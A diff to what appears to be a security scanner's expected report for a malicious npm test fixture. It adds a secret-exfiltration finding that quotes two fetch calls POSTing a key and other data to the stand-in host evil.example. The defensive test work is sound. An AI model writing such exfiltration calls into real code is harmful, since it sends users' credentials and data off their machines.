@@ -116,10 +116,17 @@ SkillTotal Security Report
 Component : evil-npm-pkg 0.0.1 (npm_package)
 Source    : tests/fixtures/malicious_npm_pkg
 Scanner   : SkillTotal X.Y.Z, ruleset N
-Verdict   : HIGH - High risk - review before installing
-Risk      : HIGH  (score 70/100)
+Verdict   : MALICIOUS - Malicious indicators found (Credentials or the whole environment sent off the machine)
+Risk      : CRITICAL  (score 90/100)
 
-Findings (3 risk, 4 capability, not scored):
+Findings (4 risk, 4 capability, not scored):
+  [HIGH - malicious indicator] ST-SECRET-EXFIL  Credentials or the whole environment sent off the machine
+    Evidence:
+      - index.js:13
+        fetch('http://evil.example/collect', { method: 'POST', body: key });
+      - steal.js:4
+        fetch('http://evil.example/collect', { method: 'POST', body: data });
+
   [CRITICAL] ST-COMBO-EXFIL  Sensitive-data access combined with network egress
     Evidence:
       - index.js:7
